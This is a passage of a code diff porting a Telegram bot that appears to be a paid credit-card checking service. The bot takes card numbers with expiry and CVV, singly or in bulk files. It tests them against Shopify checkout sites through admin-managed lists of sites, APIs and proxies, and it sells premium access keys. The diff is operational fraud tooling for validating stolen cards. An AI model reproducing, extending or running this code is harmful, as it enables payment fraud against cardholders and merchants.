-                return
-        if msg.reply_to_message:
-            rm = msg.reply_to_message
+        if not guard_premium(m): return
+        uid = m.from_user.id
+        p = m.text.strip().split(maxsplit=1)
+        if len(p) > 1:
+            c = parse_card(p[1])
+            if c:
+                _user_state[uid] = {"cards":[c]}
+                bot.reply_to(m, panel("🛒 Sɪᴛᴇ", "Cʜᴏᴏꜱᴇ ꜱɪᴛᴇ:"), reply_markup=kb_site()); return
+        if m.reply_to_message:
+            rm = m.reply_to_message
             if rm.document:
-                wait = await msg.reply("⏳ Rᴇᴀᴅɪɴɢ ꜰɪʟᴇ…")
-                fi = await bot.get_file(rm.document.file_id)
-                bio = io.BytesIO()
-                await bot.download_file(fi.file_path, bio)
-                raw = bio.getvalue().decode("utf-8", errors="ignore")
+                w = bot.reply_to(m, "⏳ Rᴇᴀᴅɪɴɢ…")
+                fi = bot.get_file(rm.document.file_id)
+                raw = bot.download_file(fi.file_path).decode("utf-8", errors="ignore")
                 cards = parse_cards(raw)
                 if not cards:
-                    await wait.edit_text("❌ Nᴏ ᴠᴀʟɪᴅ ᴄᴀʀᴅꜱ ꜰᴏᴜɴᴅ."); return
+                    bot.edit_message_text("❌ Nᴏ ᴄᴀʀᴅꜱ.", m.chat.id, w.message_id); return
                 if len(cards) > BULK_CHUNK:
                     excess = len(cards) - BULK_CHUNK
-                    overflow = cards[BULK_CHUNK:]
-                    cards = cards[:BULK_CHUNK]
-                    of_txt = "\n".join(overflow)
-                    await bot.send_document(msg.chat.id,
-                        BufferedInputFile(of_txt.encode(), filename=f"remaining_{excess}.txt"),
-                        caption=panel("📦 Rᴇᴍᴀɪɴɪɴɢ Cᴀʀᴅꜱ",
-                                      f"◈ Sᴀᴠᴇᴅ ▸ {excess}\n◈ Rᴇ-ꜱᴇɴᴅ ᴡɪᴛʜ /chk ᴀꜰᴛᴇʀ ᴛʜɪꜱ ʀᴜɴ."))
-                _user_cards[uid] = {"cards":cards, "gate":"shopify"}
-                await wait.edit_text(panel("🛒 Sɪᴛᴇ Mᴏᴅᴇ",
-                                           f"◈ {len(cards)} ᴄᴀʀᴅꜱ ʀᴇᴀᴅʏ.\n◈ Cʜᴏᴏꜱᴇ ꜱɪᴛᴇ ꜱᴏᴜʀᴄᴇ:"),
-                                    reply_markup=kb_site_mode())
-                return
+                    over = cards[BULK_CHUNK:]; cards = cards[:BULK_CHUNK]
+                    bot.send_document(m.chat.id,
+                        io.BytesIO("\n".join(over).encode()),
+                        visible_file_name=f"remaining_{excess}.txt",
+                        caption=panel("📦 Rᴇᴍᴀɪɴɪɴɢ", f"{excess} ᴄᴀʀᴅꜱ ʙᴀᴄᴋ"))
+                _user_state[uid] = {"cards":cards}
+                bot.edit_message_text(panel("🛒 Sɪᴛᴇ", f"{len(cards)} ᴄᴀʀᴅꜱ. Cʜᴏᴏꜱᴇ:"),
+                    m.chat.id, w.message_id, reply_markup=kb_site()); return
             elif rm.text:
                 cards = parse_cards(rm.text)
                 if cards:
-                    if len(cards) > BULK_CHUNK:
-                        excess = len(cards) - BULK_CHUNK
-                        overflow = cards[BULK_CHUNK:]
-                        cards = cards[:BULK_CHUNK]
-                        of_txt = "\n".join(overflow)
-                        await bot.send_document(msg.chat.id,
-                            BufferedInputFile(of_txt.encode(), filename=f"remaining_{excess}.txt"),
-                            caption=panel("📦 Rᴇᴍᴀɪɴɪɴɢ Cᴀʀᴅꜱ",
-                                          f"◈ Sᴀᴠᴇᴅ ▸ {excess}"))
-                    _user_cards[uid] = {"cards":cards, "gate":"shopify"}
-                    await msg.reply(panel("🛒 Sɪᴛᴇ Mᴏᴅᴇ",
-                                          f"◈ {len(cards)} ᴄᴀʀᴅꜱ ʀᴇᴀᴅʏ.\n◈ Cʜᴏᴏꜱᴇ ꜱɪᴛᴇ ꜱᴏᴜʀᴄᴇ:"),
-                                    reply_markup=kb_site_mode())
-                    return
-        await msg.reply(panel("📌 Uꜱᴀɢᴇ",
-            "◈ /chk cc|mm|yy|cvv\n◈ /chk  (ʀᴇᴘʟʏ ᴛᴏ .ᴛxᴛ ꜰɪʟᴇ)"))
-    except Exception as e:
-        log.warning(f"cmd_chk: {e}")
-        try: await msg.reply("⚠️ error reading input.")
-        except Exception: pass
+                    _user_state[uid] = {"cards":cards}
+                    bot.reply_to(m, panel("🛒 Sɪᴛᴇ", f"{len(cards)} ᴄᴀʀᴅꜱ. Cʜᴏᴏꜱᴇ:"),
+                                 reply_markup=kb_site()); return
+        bot.reply_to(m, panel("📌 Uꜱᴀɢᴇ", "/chk cc|mm|yy|cvv\n/chk (reply .txt)"))
+    except Exception as e: log.warning(f"chk: {e}")
 
-# ══════════════════════════════════════════════════════════════════════════════
-# /bin
-# ══════════════════════════════════════════════════════════════════════════════
-@router.message(Command("bin"))
-async def cmd_bin(msg: Message):
+# ── /bin ─────────────────────────────────────────────────────────────────────
+@bot.message_handler(commands=["bin"])
+def cmd_bin(m):
     try:
-        db_upsert_user(msg.from_user.id, msg.from_user.username)
-        parts = msg.text.strip().split(maxsplit=1)
-        raw = parts[1] if len(parts) > 1 else ""
-        if not raw and msg.reply_to_message and msg.reply_to_message.text:
-            raw = msg.reply_to_message.text.strip().splitlines()[0] if msg.reply_to_message.text.strip() else ""
+        db_upsert_user(m.from_user.id, m.from_user.username)
+        p = m.text.strip().split(maxsplit=1)
+        raw = p[1] if len(p) > 1 else ""
+        if not raw and m.reply_to_message and m.reply_to_message.text:
+            raw = m.reply_to_message.text.strip().splitlines()[0]
         b6 = _extract_b6(raw)
         if not b6:
-            await msg.reply(panel("📌 Uꜱᴀɢᴇ",
-                "◈ /bin 123456\n◈ /bin 4571730000000000\n◈ /bin 4571730000000000|12|28|123"))
-            return
-        wait = await msg.reply("⏳ Lᴏᴏᴋɪɴɢ ᴜᴘ…")
-        info = await _lookup_bin(b6)
-        await wait.edit_text(panel("🔎 Bɪɴ Lᴏᴏᴋᴜᴘ",
-                                    f"◈ Bɪɴ ▸ <code>{b6}</code>\n◈ Iɴꜰᴏ ▸ {info}"))
-    except Exception as e:
-        log.warning(f"cmd_bin: {e}")
+            bot.reply_to(m, panel("📌", "/bin 123456\n/bin 4571730000000000")); return
+        w = bot.reply_to(m, "⏳ Lᴏᴏᴋɪɴɢ…")
+        info = asyncio.run(_lookup_bin(b6))
+        bot.edit_message_text(panel("🔎 Bɪɴ", f"<code>{b6}</code>\n{info}"),
+                              m.chat.id, w.message_id)
+    except Exception as e: log.warning(f"bin: {e}")
 
-# ══════════════════════════════════════════════════════════════════════════════
-# ADMIN COMMANDS
-# ══════════════════════════════════════════════════════════════════════════════
-@router.message(Command("genkey"))
-async def cmd_genkey(msg: Message):
+# ── admin commands ───────────────────────────────────────────────────────────
+@bot.message_handler(commands=["genkey"])
+def cmd_genkey(m):
+    if not guard_admin(m): return
+    p = m.text.strip().split()
+    if len(p) < 4: bot.reply_to(m, "/genkey plan days max_users [qty]"); return
     try:
-        if not guard_admin_msg(msg): return
-        parts = msg.text.strip().split()
-        if len(parts) < 4:
-            await msg.reply(panel("📌 Uꜱᴀɢᴇ",
-                "◈ /genkey [plan] [days] [max_users] [qty=1]")); return
-        plan, days, max_u = parts[1], int(parts[2]), int(parts[3])
-        qty = int(parts[4]) if len(parts) > 4 else 1
+        plan, days, mx = p[1], int(p[2]), int(p[3])
+        qty = int(p[4]) if len(p) > 4 else 1
         keys = []
         for _ in range(qty):
-            slug = "MULTI" if max_u > 1 else "SOLO"
-            rand = "".join(random.choices(string.ascii_uppercase+string.digits, k=6))
-            k = f"{slug}-{rand}-{days}D-{max_u}U"
-            db_save_key(k, plan, days, max_u, msg.from_user.id)
-            keys.append(k)
-        keys_txt = "\n".join(f"◈ <code>{k}</code>" for k in keys)
-        await msg.reply(panel("🔑 Kᴇʏꜱ Gᴇɴᴇʀᴀᴛᴇᴅ",
-            f"◈ Pʟᴀɴ ▸ {plan.title()}\n◈ Dᴀʏꜱ ▸ {days}\n"
-            f"◈ Mᴀx Usᴇʀs ▸ {max_u}\n◈ Qᴛʏ ▸ {qty}\n{D2}\n{keys_txt}\n{D2}\n"
-            f"💡 /redeem KEY"))
-    except Exception as e:
-        log.warning(f"cmd_genkey: {e}")
+            slug = "MULTI" if mx > 1 else "SOLO"
+            k = f"{slug}-{''.join(random.choices(string.ascii_uppercase+string.digits, k=6))}-{days}D-{mx}U"
+            db_save_key(k, plan, days, mx, m.from_user.id); keys.append(k)
+        bot.reply_to(m, panel("🔑 Kᴇʏꜱ", "\n".join(f"<code>{k}</code>" for k in keys)))
+    except Exception as e: log.warning(f"genkey: {e}")
 
-@router.message(Command("adduser"))
-async def cmd_adduser(msg: Message):
+@bot.message_handler(commands=["addsite"])
+def cmd_addsite(m):
+    if not guard_admin(m): return
     try:
-        if not guard_admin_msg(msg): return
-        parts = msg.text.strip().split()
-        if len(parts) < 4:
-            await msg.reply(panel("📌 Uꜱᴀɢᴇ", "◈ /adduser [uid] [plan] [days]")); return
-        target, plan, days = int(parts[1]), parts[2], int(parts[3])
-        db_upsert_user(target, "")
-        db_set_plan(target, plan, days)
-        await msg.reply(panel("✅ Uꜱᴇʀ Uᴘᴅᴀᴛᴇᴅ",
-            f"◈ UID  ▸ <code>{target}</code>\n◈ Pʟᴀɴ ▸ {plan}\n◈ Dᴀʏꜱ ▸ {days}"))
-    except Exception as e:
-        log.warning(f"cmd_adduser: {e}")
+        text = ""
+        if m.reply_to_message:
+            rm = m.reply_to_message
+            if rm.document:
+                fi = bot.get_file(rm.document.file_id)
+                text = bot.download_file(fi.file_path).decode("utf-8", errors="ignore")
+            elif rm.text: text = rm.text
+        if not text and len(m.text.split()) > 1:
+            text = " ".join(m.text.split()[1:]).replace(",", "\n")
+        added = 0
+        for line in text.splitlines():
+            u = line.strip().rstrip("/")
+            if not u: continue
+            if not u.startswith("http"): u = "https://" + u
+            if _append_line(F_SITES, u): added += 1
+        _refresh_site()
+        bot.reply_to(m, panel("✅ Sɪᴛᴇꜱ", f"Aᴅᴅᴇᴅ {added} · Tᴏᴛᴀʟ {len(_read_lines(F_SITES))}"))
+    except Exception as e: log.warning(f"addsite: {e}")
 
-@router.message(Command("ban"))
-async def cmd_ban(msg: Message):
+@bot.message_handler(commands=["addapi"])
+def cmd_addapi(m):
+    if not guard_admin(m): return
     try:
-        if not guard_admin_msg(msg): return
-        parts = msg.text.strip().split()
-        if len(parts) < 2:
-            await msg.reply("Usage: /ban [uid]"); return
-        target = int(parts[1])
+        text = m.reply_to_message.text if m.reply_to_message and m.reply_to_message.text else \
+               (" ".join(m.text.split()[1:]) if len(m.text.split()) > 1 else "")
+        added = 0
+        for line in text.splitlines():
+            u = line.strip()
+            if not u: continue
+            if not u.startswith("http"): u = "https://" + u
+            if _append_line(F_APIS, u):
+                _api_alive[u] = True; _api_fails[u] = 0; added += 1
+        _refresh_api()
+        bot.reply_to(m, panel("✅ Aᴘɪꜱ", f"Aᴅᴅᴇᴅ {added} · Tᴏᴛᴀʟ {len(_read_lines(F_APIS))}"))
+    except Exception as e: log.warning(f"addapi: {e}")
+
+@bot.message_handler(commands=["delapi"])
+def cmd_delapi(m):
+    if not guard_admin(m): return
+    p = m.text.strip().split(maxsplit=1)
+    if len(p) < 2: bot.reply_to(m, "/delapi <url>\n/delapi parked"); return
+    arg = p[1].strip()
+    if arg.lower() == "parked":
+        with _flocks[F_APIS]:
+            ex = [u for u in _read_lines(F_APIS) if _api_alive.get(u, True)]
+            _write_lines(F_APIS, ex)
+        _refresh_api()
+        bot.reply_to(m, panel("🗑 Pᴜʀɢᴇᴅ", f"{len(ex)} ʀᴇᴍᴀɪɴ")); return
+    ok = _remove_line(F_APIS, arg); _refresh_api()
+    bot.reply_to(m, panel("🗑 Dᴇʟᴇᴛᴇᴅ" if ok else "❌ Nᴏᴛ Fᴏᴜɴᴅ", arg))
+
+@bot.message_handler(commands=["addpxy"])
+def cmd_addpxy(m):
+    if not guard_admin(m): return
+    try:
+        text = ""
+        if m.reply_to_message:
+            rm = m.reply_to_message
+            if rm.document:
+                fi = bot.get_file(rm.document.file_id)
+                text = bot.download_file(fi.file_path).decode("utf-8", errors="ignore")
+            elif rm.text: text = rm.text
+        if not text and len(m.text.split()) > 1:
+            text = " ".join(m.text.split()[1:]).replace(",", "\n")
+        added = 0
+        for line in text.splitlines():
+            p = normalise_proxy(line)
+            if p and _append_line(F_PROXY, p): added += 1
+        bot.reply_to(m, panel("✅ Pʀᴏxɪᴇꜱ", f"Aᴅᴅᴇᴅ {added} · Tᴏᴛᴀʟ {len(_read_lines(F_PROXY))}"))
+    except Exception as e: log.warning(f"addpxy: {e}")
+
+@bot.message_handler(commands=["adduser"])
+def cmd_adduser(m):
+    if not guard_admin(m): return
+    p = m.text.strip().split()
+    if len(p) < 4: bot.reply_to(m, "/adduser uid plan days"); return
+    try:
+        target, plan, days = int(p[1]), p[2], int(p[3])
+        db_upsert_user(target, ""); db_set_plan(target, plan, days)
+        bot.reply_to(m, panel("✅", f"UID {target} · {plan} · {days}d"))
+    except Exception as e: log.warning(f"adduser: {e}")
+
+@bot.message_handler(commands=["ban"])
+def cmd_ban(m):
+    if not guard_admin(m): return
+    p = m.text.strip().split()
+    if len(p) < 2: bot.reply_to(m, "/ban uid"); return
+    try:
+        target = int(p[1])
         with _dbl, dbc() as c:
             c.execute("UPDATE users SET plan='banned',expires=0 WHERE uid=?", (target,))
-        await msg.reply(panel("🔨 Bᴀɴɴᴇᴅ", f"◈ UID ▸ <code>{target}</code>"))
-    except Exception as e:
-        log.warning(f"cmd_ban: {e}")
+        bot.reply_to(m, panel("🔨 Bᴀɴɴᴇᴅ", str(target)))
+    except Exception as e: log.warning(f"ban: {e}")
 
-@router.message(Command("addsite"))
-async def cmd_addsite(msg: Message):
+@bot.message_handler(commands=["broadcast"])
+def cmd_broadcast(m):
+    if not guard_admin(m): return
     try:
-        if not guard_admin_msg(msg): return
-        text = ""
-        if msg.reply_to_message:
-            rm = msg.reply_to_message
-            if rm.document:
-                fi = await bot.get_file(rm.document.file_id)
-                bio = io.BytesIO()
-                await bot.download_file(fi.file_path, bio)
-                text = bio.getvalue().decode("utf-8", errors="ignore")
-            elif rm.text:
-                text = rm.text
-        if not text and len(msg.text.strip().split()) > 1:
-            text = " ".join(msg.text.strip().split()[1:]).replace(",", "\n")
-        if not text.strip():
-            await msg.reply(panel("📌 Uꜱᴀɢᴇ",
-                "◈ /addsite https://store.com\n◈ Rᴇᴘʟʏ ᴛᴏ .ᴛxᴛ ꜰɪʟᴇ")); return
-        added = 0; total_in = 0
-        with _file_locks[F_SITES]:
-            for line in text.splitlines():
-                u = line.strip().rstrip("/")
-                if not u: continue
-                if not u.startswith("http"): u = "https://" + u
-                total_in += 1
-                if _append_line(F_SITES, u): added += 1
-        _refresh_sites()
-        await msg.reply(panel("✅ Sɪᴛᴇꜱ Aᴅᴅᴇᴅ",
-            f"◈ Aᴅᴅᴇᴅ ▸ {added}/{total_in}\n◈ Tᴏᴛᴀʟ  ▸ {len(_read_lines(F_SITES))}"))
-    except Exception as e:
-        log.warning(f"cmd_addsite: {e}")
-
-@router.message(Command("addapi"))
-async def cmd_addapi(msg: Message):
-    try:
-        if not guard_admin_msg(msg): return
-        text = ""
-        if msg.reply_to_message and msg.reply_to_message.text:
-            text = msg.reply_to_message.text
-        elif len(msg.text.strip().split()) > 1:
-            text = " ".join(msg.text.strip().split()[1:])
-        added = 0
-        with _file_locks[F_APIS]:
-            for line in text.splitlines():
-                u = line.strip()
-                if not u: continue
-                if not u.startswith("http"): u = "https://" + u
-                if _append_line(F_APIS, u):
-                    added += 1
-                    _api_alive[u] = True
-                    _api_fails[u] = 0
-                    _api_lastp[u] = 0
-        _refresh_api()
-        await msg.reply(panel("✅ Aᴘɪꜱ Aᴅᴅᴇᴅ",
-            f"◈ Aᴅᴅᴇᴅ ▸ {added}\n◈ Tᴏᴛᴀʟ  ▸ {len(_read_lines(F_APIS))}"))
-    except Exception as e:
-        log.warning(f"cmd_addapi: {e}")
-
-@router.message(Command("delapi"))
-async def cmd_delapi(msg: Message):
-    try:
-        if not guard_admin_msg(msg): return
-        parts = msg.text.strip().split(maxsplit=1)
-        if len(parts) < 2:
-            await msg.reply(panel("📌 Uꜱᴀɢᴇ",
-                "◈ /delapi <url>\n◈ /delapi parked")); return
-        arg = parts[1].strip()
-        if arg.lower() == "parked":
-            parked = [u for u in _read_lines(F_APIS) if not _api_alive.get(u, True)]
-            with _file_locks[F_APIS]:
-                existing = _read_lines(F_APIS)
-                existing = [u for u in existing if _api_alive.get(u, True)]
-                _write_lines(F_APIS, existing)
-            _refresh_api()
-            await msg.reply(panel("🗑 Pᴀʀᴋᴇᴅ APIs Pᴜʀɢᴇᴅ", f"◈ Rᴇᴍᴏᴠᴇᴅ ▸ {len(parked)}")); return
-        with _file_locks[F_APIS]:
-            ok = _remove_line(F_APIS, arg)
-        _refresh_api()
-        await msg.reply(panel("🗑 API Dᴇʟᴇᴛᴇᴅ" if ok else "❌ Nᴏᴛ Fᴏᴜɴᴅ",
-            f"◈ URL ▸ <code>{arg}</code>"))
-    except Exception as e:
-        log.warning(f"cmd_delapi: {e}")
-
-@router.message(Command("addpxy"))
-async def cmd_addpxy(msg: Message):
-    try:
-        if not guard_admin_msg(msg): return
-        text = ""
-        if msg.reply_to_message:
-            rm = msg.reply_to_message
-            if rm.document:
-                fi = await bot.get_file(rm.document.file_id)
-                bio = io.BytesIO()
-                await bot.download_file(fi.file_path, bio)
-                text = bio.getvalue().decode("utf-8", errors="ignore")
-            elif rm.text:
-                text = rm.text
-        if not text and len(msg.text.strip().split()) > 1:
-            text = " ".join(msg.text.strip().split()[1:]).replace(",", "\n")
-        added = 0
-        with _file_locks[F_PROXY]:
-            for line in text.splitlines():
-                p = normalise_proxy(line)
-                if p and _append_line(F_PROXY, p): added += 1
-        await msg.reply(panel("✅ Pʀᴏxɪᴇꜱ Aᴅᴅᴇᴅ",
-            f"◈ Aᴅᴅᴇᴅ ▸ {added}\n◈ Tᴏᴛᴀʟ  ▸ {len(_read_lines(F_PROXY))}"))
-    except Exception as e:
-        log.warning(f"cmd_addpxy: {e}")
-
-async def _probe_api(url: str) -> bool:
-    for path in ("/health", "/shopii/health", "/"):
-        try:
-            async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=8)) as s:
-                async with s.get(url.rstrip("/") + path) as r:
-                    if 200 <= r.status < 300: return True
-                    if r.status in (401, 403, 404, 405) and path != "/": return True
-        except Exception:
-            continue
-    return False
-
-async def _health_all_apis(notify_cid: int = 0) -> tuple[int,int]:
-    try:
-        urls = _read_lines(F_APIS)
-        if not urls: return 0, 0
-        sem = asyncio.Semaphore(20)
-        async def _one(u):
-            async with sem:
-                try:
-                    ok = await _probe_api(u)
-                except Exception:
-                    ok = False
-                _mark_api(u, ok)
-                return ok
-        results = await asyncio.gather(*[_one(u) for u in urls], return_exceptions=True)
-        alive = sum(1 for r in results if r is True)
-        dead  = len(results) - alive
-        if notify_cid:
-            try:
-                await bot.send_message(notify_cid, panel("📡 API Hᴇᴀʟᴛʜ",
-                    f"◈ Aʟɪᴠᴇ   ▸ {alive}\n◈ Pᴀʀᴋᴇᴅ ▸ {dead}\n"
-                    f"◈ Tᴏᴛᴀʟ   ▸ {len(urls)}\n⏱ {ist_now()}"))
-            except Exception: pass
-        return alive, dead
-    except Exception as e:
-        log.warning(f"_health_all_apis: {e}")
-        return 0, 0
-
-@router.message(Command("apihealth"))
-async def cmd_apihealth(msg: Message):
-    try:
-        if not guard_admin_msg(msg): return
-        wait = await msg.reply("🩺 Pʀᴏʙɪɴɢ APIs…")
-        alive, dead = await _health_all_apis()
-        await wait.edit_text(panel("📡 API Hᴇᴀʟᴛʜ",
-            f"◈ Aʟɪᴠᴇ   ▸ {alive}\n◈ Pᴀʀᴋᴇᴅ ▸ {dead}\n⏱ {ist_now()}"))
-    except Exception as e:
-        log.warning(f"cmd_apihealth: {e}")
-
-@router.message(Command("broadcast"))
-async def cmd_broadcast(msg: Message):
-    try:
-        if not guard_admin_msg(msg): return
-        src = msg.reply_to_message
-        if not src:
-            await msg.reply(panel("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ",
-                "◈ Rᴇᴘʟʏ ᴛᴏ ᴀ ᴍᴇꜱꜱᴀɢᴇ ᴡɪᴛʜ <code>/broadcast</code>")); return
-        raw = src.text or src.caption or ""
-        if not raw.strip():
-            await msg.reply(panel("❌ Bʀᴏᴀᴅᴄᴀꜱᴛ Fᴀɪʟᴇᴅ",
-                "◈ Tʜᴇ ʀᴇᴘʟɪᴇᴅ ᴍᴇꜱꜱᴀɢᴇ ʜᴀꜱ ɴᴏ ᴛᴇxᴛ.")); return
+        src = m.reply_to_message
+        if not src or not (src.text or src.caption):
+            bot.reply_to(m, panel("📢", "Rᴇᴘʟʏ ᴛᴏ ᴀ ᴍᴇꜱꜱᴀɢᴇ")); return
+        raw = src.text or src.caption
         styled = to_styled(raw)
         body = f"<b>{styled}</b>"
         chunks = [body[i:i+4000] for i in range(0, len(body), 4000)] or [body]
-        uids = db_all_uids()
         ok = fail = 0
-        for target in uids:
+        for uid in db_all_uids():
             try:
-                for chunk in chunks:
-                    await bot.send_message(target, chunk)
-                    await asyncio.sleep(0.03)
+                for ch in chunks:
+                    bot.send_message(uid, ch, parse_mode="HTML"); time.sleep(0.03)
                 ok += 1
             except Exception: fail += 1
-        preview = styled[:200] + ("…" if len(styled) > 200 else "")
-        await msg.reply(panel("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ Dᴏɴᴇ",
-            f"◈ Sᴇɴᴛ    ▸ {ok}\n◈ Fᴀɪʟᴇᴅ  ▸ {fail}\n"
-            f"◈ Tᴏᴛᴀʟ   ▸ {len(uids)}\n{D2}\n◈ Pʀᴇᴠɪᴇᴡ ▸ {preview}"))
-    except Exception as e:
-        log.warning(f"cmd_broadcast: {e}")
+        bot.reply_to(m, panel("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ",
+            f"Sᴇɴᴛ {ok} · Fᴀɪʟᴇᴅ {fail}"))
+    except Exception as e: log.warning(f"broadcast: {e}")
 
-@router.message(Command("stats"))
-@router.message(Command("status"))
-async def cmd_stats(msg: Message):
+@bot.message_handler(commands=["stats","status"])
+def cmd_stats(m):
     try:
-        db_upsert_user(msg.from_user.id, msg.from_user.username)
+        db_upsert_user(m.from_user.id, m.from_user.username)
         tu, tp, tk = db_stats()
         apis_alive = sum(1 for u in _read_lines(F_APIS) if _api_alive.get(u, True))
         apis_park  = len(_read_lines(F_APIS)) - apis_alive
-        body = (
-            f"◈ Uꜱᴇʀꜱ    ▸ {tu}  (💎 {tp} ᴘʀᴇᴍɪᴜᴍ)\n"
-            f"◈ Sɪᴛᴇꜱ    ▸ {len(_read_lines(F_SITES))}\n"
-            f"◈ Pʀᴏxɪᴇꜱ  ▸ {len(_read_lines(F_PROXY))} ᴀʟɪᴠᴇ\n"
-            f"◈ Aᴘɪꜱ     ▸ {apis_alive} ᴀʟɪᴠᴇ · {apis_park} ᴘᴀʀᴋᴇᴅ\n"
-            f"◈ Kᴇʏꜱ     ▸ {tk}\n{D2}\n⏱ {ist_now()}"
-        )
-        await msg.reply(panel("📊 Bᴏᴛ Sᴛᴀᴛꜱ", body, f"🤖 {BOT_NAME}"))
-    except Exception as e:
-        log.warning(f"cmd_stats: {e}")
+        body = (f"◈ Uꜱᴇʀꜱ    ▸ {tu} (💎 {tp})\n"
+                f"◈ Sɪᴛᴇꜱ    ▸ {len(_read_lines(F_SITES))}\n"
+                f"◈ Pʀᴏxɪᴇꜱ  ▸ {len(_read_lines(F_PROXY))}\n"
+                f"◈ Aᴘɪꜱ     ▸ {apis_alive} ᴀʟɪᴠᴇ · {apis_park} ᴘᴀʀᴋᴇᴅ\n"
+                f"◈ Kᴇʏꜱ     ▸ {tk}\n{D2}\n⏱ {ist_now()}")
+        bot.reply_to(m, panel("📊 Sᴛᴀᴛꜱ", body, f"🤖 {BOT_NAME}"))
+    except Exception as e: log.warning(f"stats: {e}")
 
-# ══════════════════════════════════════════════════════════════════════════════
-# FSM — custom site input
-# ══════════════════════════════════════════════════════════════════════════════
-@router.message(St.awaiting_site, F.text)
-async def handle_custom_site_input(msg: Message, state: FSMContext):
+# ── FSM custom site ──────────────────────────────────────────────────────────
+@bot.message_handler(func=lambda m: _user_state.get(m.from_user.id, {}).get("awaiting_site"))
+def fsm_site(m):
     try:
-        uid = msg.from_user.id
-        url = msg.text.strip().rstrip("/")
+        uid = m.from_user.id
+        url = m.text.strip().rstrip("/")
         if not url.startswith("http"): url = "https://" + url
-        _user_cards.setdefault(uid, {})["site"] = url
-        await state.clear()
-        await msg.answer(panel("🌐 Pʀᴏxʏ Mᴏᴅᴇ",
-            f"◈ Sɪᴛᴇ ꜱᴇᴛ ▸ <code>{url}</code>\n◈ Uꜱᴇ ᴘʀᴏxʏ?"),
-            reply_markup=kb_proxy_mode())
-    except Exception as e:
-        log.warning(f"fsm_site: {e}")
+        _user_state[uid]["site"] = url
+        _user_state[uid]["awaiting_site"] = False
+        bot.send_message(m.chat.id,
+            panel("🌐 Pʀᴏxʏ", f"Sɪᴛᴇ ▸ <code>{url}</code>\nUsᴇ ᴘʀᴏxʏ?"),
+            reply_markup=kb_proxy())
+    except Exception as e: log.warning(f"fsm_site: {e}")
 
-# ══════════════════════════════════════════════════════════════════════════════
-# CALLBACKS
-# ══════════════════════════════════════════════════════════════════════════════
-async def _safe_edit(cb: CallbackQuery, text: str, markup=None):
+# ── callback ─────────────────────────────────────────────────────────────────
+@bot.callback_query_handler(func=lambda c: True)
+def handle_cb(call):
     try:
-        await cb.message.edit_text(text, reply_markup=markup)
-    except Exception:
-        try:
-            await cb.message.answer(text, reply_markup=markup)
-        except Exception: pass
-
-@router.callback_query(F.data == "noop")
-async def cb_noop(cb: CallbackQuery):
-    try: await cb.answer()
-    except Exception: pass
-
-@router.callback_query(F.data.startswith("stop_"))
-async def cb_stop(cb: CallbackQuery):
-    try:
-        target = int(cb.data.split("_")[1])
-        uid = cb.from_user.id
-        if uid != target and uid not in ADMIN_IDS:
-            await cb.answer("🚫 Nᴏᴛ ʏᴏᴜʀꜱ.", show_alert=True); return
-        ev = _bulk_stop.get(target)
-        if ev and _bulk_active.get(target):
-            ev.set()
-            tasks = _running_tasks.get(target, set())
-            for t in list(tasks):
-                try: t.cancel()
-                except Exception: pass
-            await cb.answer("⛔ Sᴛᴏᴘᴘɪɴɢ…")
-        else:
-            await cb.answer("ɴᴏ ᴀᴄᴛɪᴠᴇ ᴄʜᴇᴄᴋ.", show_alert=True)
-    except Exception as e:
-        log.warning(f"cb_stop: {e}")
-
-@router.callback_query(F.data == "menu_main")
-async def cb_menu_main(cb: CallbackQuery):
-    try:
-        uid = cb.from_user.id; uname = cb.from_user.username or str(uid)
+        uid   = call.from_user.id
+        uname = call.from_user.username or str(uid)
+        data  = call.data
+        cid   = call.message.chat.id
+        mid   = call.message.message_id
         db_upsert_user(uid, uname)
-        body = (f"◈ Uꜱᴇʀ  ▸ @{uname}\n◈ Pʟᴀɴ  ▸ {db_plan_label(uid)}\n{D2}\n"
-                f"◈ Oᴡɴᴇʀ ▸ {OWNER_TG}\n◈ Cʜᴀɴ  ▸ {OWNER_CHAN}")
-        await _safe_edit(cb, panel(f"⚡ {BOT_NAME}", body, "👇 Sᴇʟᴇᴄᴛ ᴀɴ ᴏᴘᴛɪᴏɴ ʙᴇʟᴏᴡ"), kb_main(uid))
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_menu_main: {e}")
 
-@router.callback_query(F.data == "menu_checker")
-async def cb_menu_checker(cb: CallbackQuery):
-    try:
-        uid = cb.from_user.id
-        if not db_is_premium(uid):
-            await cb.answer("🔒 Pʀᴇᴍɪᴜᴍ ʀᴇǫᴜɪʀᴇᴅ.", show_alert=True); return
-        body = (f"◈ Pʟᴀɴ  ▸ {db_plan_label(uid)}\n{D2}\n"
-                f"◈ /chk cc|mm|yy|cvv  → Sʜᴏᴘɪꜰʏ\n"
-                f"◈ /bin 123456        → Bɪɴ Lᴏᴏᴋᴜᴘ\n"
-                f"◈ Bᴜʟᴋ ᴄʜᴜɴᴋ  ▸ {BULK_CHUNK}")
-        await _safe_edit(cb, panel("🔍 Cʜᴇᴄᴋᴇʀ", body), kb_checker())
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_menu_checker: {e}")
-
-@router.callback_query(F.data == "menu_buy")
-async def cb_menu_buy(cb: CallbackQuery):
-    try:
-        b = InlineKeyboardBuilder()
-        b.row(btn("💎 Bᴜʏ Nᴏᴡ", url=f"https://t.me/{OWNER_TG.lstrip('@')}"))
-        b.row(btn("🔙 Bᴀᴄᴋ", cb="menu_main"))
-        body = (f"◈ 7 Dᴀʏꜱ   ▸ $7\n◈ 1 Mᴏɴᴛʜ  ▸ $15\n◈ 3 Mᴏɴᴛʜꜱ ▸ $35\n{D2}\n"
-                f"⭐ Uɴʟɪᴍɪᴛᴇᴅ ᴄʜᴇᴄᴋꜱ\n⭐ Sʜᴏᴘɪꜰʏ Gᴀᴛᴇ\n⭐ Pʀɪᴏʀɪᴛʏ Sᴜᴘᴘᴏʀᴛ")
-        await _safe_edit(cb, panel("💎 Pʀᴇᴍɪᴜᴍ Pʟᴀɴꜱ", body, f"Cᴏɴᴛᴀᴄᴛ {OWNER_TG}"), b.as_markup())
-        await cb.answer()
-    except Exception as e:
-        log.warning(f"cb_menu_buy: {e}")
-
-@router.callback_query(F.data == "menu_tools")
-async def cb_menu_tools(cb: CallbackQuery):
-    try:
-        body = ("◈ /bin 123456  ▸ Bɪɴ Lᴏᴏᴋᴜᴘ\n"
-                "◈ /mykey       ▸ Mʏ Kᴇʏꜱ\n"
